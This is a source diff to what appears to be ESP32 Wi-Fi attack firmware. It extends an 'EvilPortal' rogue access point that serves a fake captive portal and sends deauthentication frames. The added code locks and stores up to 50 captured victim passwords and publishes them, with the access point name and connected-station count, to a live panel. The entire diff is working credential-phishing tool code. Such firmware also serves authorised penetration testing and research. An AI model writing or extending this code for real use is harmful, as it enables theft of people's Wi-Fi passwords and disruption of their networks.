@@ -7,7 +7,21 @@
 #include "core/wifi/webInterface.h"
 #include "core/wifi/wifi_common.h"
 #include "esp_wifi.h"
+#include <freertos/semphr.h>
 #include "wifi_atks.h"
+
+// Guards _panelCreds: appended on the AsyncTCP task (credsController),
+// copied on loopTask (publishPanel).
+static SemaphoreHandle_t panelCredsMx = nullptr;
+struct PanelCredsLock {
+    PanelCredsLock() {
+        if (!panelCredsMx) panelCredsMx = xSemaphoreCreateRecursiveMutex();
+        if (panelCredsMx) xSemaphoreTakeRecursive(panelCredsMx, portMAX_DELAY);
+    }
+    ~PanelCredsLock() {
+        if (panelCredsMx) xSemaphoreGiveRecursive(panelCredsMx);
+    }
+};
 
 static DNSServer &sharedEvilPortalDnsServer() {
     static DNSServer server;
@@ -287,8 +301,24 @@ void EvilPortal::restartWiFi(bool reset) {
 
 void EvilPortal::resetCapturedCredentials(void) { previousTotalCapturedCredentials = -1; }
 
+void EvilPortal::publishPanel(bool force) {
+    if (_backgroundMode) return;
+    uint32_t now = millis();
+    if (!force && now - _lastPanelPublishMs < 250) return;
+    _lastPanelPublishMs = now;
+    std::vector<ToolCred> creds;
+    {
+        PanelCredsLock lock;
+        creds = _panelCreds;
+    }
+    toolPublishEvilPortal(
+        apName, (int)WiFi.softAPgetStationNum(), totalCapturedCredentials, creds
+    );
+}
+
 void EvilPortal::loop() {
     if (_backgroundMode) return;
+    publishPanel(true);
 
     int lastDeauthTime = millis();
     bool shouldRedraw = true;
@@ -307,6 +337,7 @@ void EvilPortal::loop() {
         }
 
         dnsServer->processNextRequest();
+        publishPanel();
 
         if (!isDeauthHeld && (millis() - lastDeauthTime) > 250 && _deauth) {
             send_raw_frame(deauth_frame, 26);
@@ -359,6 +390,7 @@ void EvilPortal::loop() {
                 wifiDisconnect();
                 vTaskDelay(100 / portTICK_PERIOD_MS);
 
+                toolPublishEvilPortalEnded();
                 return;
             }
             shouldRedraw = true;
@@ -674,6 +706,8 @@ void EvilPortal::portalController(AsyncWebServerRequest *request) {
 void EvilPortal::credsController(AsyncWebServerRequest *request) {
     String htmlResponse = "<li>";
     String passwordValue = "";
+    String panelPassword = ""; // masked per evilPortalPasswordMode below
+    bool hasPanelPassword = false;
     String csvLine = "";
     String key;
     lastCred = "";
@@ -704,6 +738,10 @@ void EvilPortal::credsController(AsyncWebServerRequest *request) {
             }
         }
 
+        if (key == "password") {
+            panelPassword = valueBuffer;
+            hasPanelPassword = true;
+        }
         htmlResponse += key + ": " + valueBuffer + "<br>\n";
         if (i > 0) { csvLine += ","; }
 
@@ -737,6 +775,11 @@ void EvilPortal::credsController(AsyncWebServerRequest *request) {
     }
 
     capturedCredentialsHtml = htmlResponse + capturedCredentialsHtml;
+    if (hasPanelPassword) {
+        PanelCredsLock lock;
+        _panelCreds.push_back({apName, panelPassword});
+        if (_panelCreds.size() > 50) _panelCreds.erase(_panelCreds.begin());
+    }
     totalCapturedCredentials++;
 }
 
